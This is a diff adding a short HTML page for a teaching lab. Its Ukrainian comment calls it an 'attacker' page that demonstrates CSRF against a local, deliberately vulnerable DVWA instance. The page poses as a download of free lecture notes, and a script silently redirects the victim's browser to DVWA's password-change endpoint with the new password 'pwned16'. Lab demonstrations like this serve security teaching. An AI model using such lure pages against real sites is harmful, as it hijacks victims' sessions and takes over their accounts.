@@ -1,0 +1,14 @@
+<!doctype html>
+<!-- Сторінка «зловмисника» для демонстрації CSRF проти ВИХІДНОГО (вразливого) стенда 4281. -->
+<html lang="uk">
+<head><meta charset="utf-8"><title>Безкоштовні конспекти БПЗ</title></head>
+<body>
+<h1>Завантаження конспекту…</h1>
+<p>Сторінка непомітно відправляє запит до DVWA (4281) від імені жертви.</p>
+<script>
+  setTimeout(function () {
+    location.href = "http://127.0.0.1:4281/vulnerabilities/csrf/?password_new=pwned16&password_conf=pwned16&Change=Change";
+  }, 300);
+</script>
+</body>
+</html>
